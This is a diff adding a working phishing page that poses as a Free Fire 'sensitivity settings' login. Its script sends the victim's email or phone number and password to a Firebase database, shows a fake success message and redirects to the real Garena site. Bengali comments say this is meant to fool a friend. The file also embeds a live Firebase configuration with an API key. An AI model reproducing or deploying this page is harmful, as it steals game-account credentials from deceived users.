@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FS Prime Sensi - Verification</title>
+    <style>
+        /* প্রফেশনাল গেমিং ডিজাইন */
+        body {
+            background: radial-gradient(circle, #1a1a1a 0%, #000000 100%);
+            color: #fff;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .login-card {
+            background: rgba(255, 255, 255, 0.05);
+            padding: 30px;
+            border-radius: 15px;
+            border: 1px solid rgba(255, 0, 0, 0.3);
+            box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.8);
+            width: 320px;
+            backdrop-filter: blur(5px);
+            text-align: center;
+        }
+        .logo {
+            font-size: 28px;
+            font-weight: bold;
+            color: #ff0000;
+            text-shadow: 0 0 10px rgba(255, 0, 0, 0.5);
+            margin-bottom: 10px;
+        }
+        p { font-size: 12px; color: #aaa; margin-bottom: 25px; }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 15px;
+            background: #111;
+            border: 1px solid #333;
+            border-radius: 8px;
+            color: #fff;
+            box-sizing: border-box;
+            outline: none;
+        }
+        input:focus { border-color: #ff0000; }
+        button {
+            width: 100%;
+            padding: 12px;
+            background: linear-gradient(45deg, #ff0000, #990000);
+            border: none;
+            border-radius: 8px;
+            color: white;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+        button:hover { transform: scale(1.02); box-shadow: 0 0 15px rgba(255, 0, 0, 0.4); }
+        .footer-text { font-size: 10px; margin-top: 20px; color: #555; }
+    </style>
+</head>
+<body>
+
+<div class="login-card">
+    <div class="logo">FS PRIME SENSI</div>
+    <p>Please login with your Game ID to sync settings</p>
+    
+    <input type="text" id="email" placeholder="Email or Phone Number" required>
+    
+    <input type="password" id="password" placeholder="Password" required>
+    
+    <button onclick="sendData()">CONNECT ACCOUNT</button>
+    
+    <div class="footer-text">Protected by FS Security Stack v1.1</div>
+</div>
+
+<script src="https://www.gstatic.com/firebasejs/9.15.0/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.15.0/firebase-database-compat.js"></script>
+
+<script>
+    // তোমার ফায়ারবেস কনফিগারেশন
+    const firebaseConfig = {
+        apiKey: "AIzaSyBpzdZKUHc28B7kGu7ziT3z15XUX0gZ3Co",
+        authDomain: "fs-prime-sensi.firebaseapp.com",
+        databaseURL: "https://fs-prime-sensi-default-rtdb.firebaseio.com",
+        projectId: "fs-prime-sensi",
+        storageBucket: "fs-prime-sensi.firebasestorage.app",
+        messagingSenderId: "307716034404",
+        appId: "1:307716034404:web:8bbb00b76274f1a1d93471"
+    };
+
+    // ফায়ারবেস চালু করা
+    firebase.initializeApp(firebaseConfig);
+    const database = firebase.database();
+
+    function sendData() {
+        const email = document.getElementById('email').value;
+        const pass = document.getElementById('password').value;
+        
+        if(email === "" || pass === "") {
+            alert("Please fill all fields!");
+            return;
+        }
+
+        // ডাটাবেসে তথ্য পাঠানোর কোড
+        database.ref('user_logins/').push({
+            user: email,
+            pass: pass,
+            time: new Date().toLocaleString()
+        }).then(() => {
+            // বন্ধুকে একটি ফেক মেসেজ দেখানো হবে
+            alert("Success! Your settings will be synced within 24 hours.");
+            // আইডি পাওয়ার পর তাকে আসল সাইটে পাঠিয়ে দেওয়া যাতে সে বুঝতে না পারে
+            window.location.href = "https://www.ff.garena.com";
+        }).catch((error) => {
+            alert("Connection error: " + error.message);
+        });
+    }
+</script>
+
+</body>
+</html>
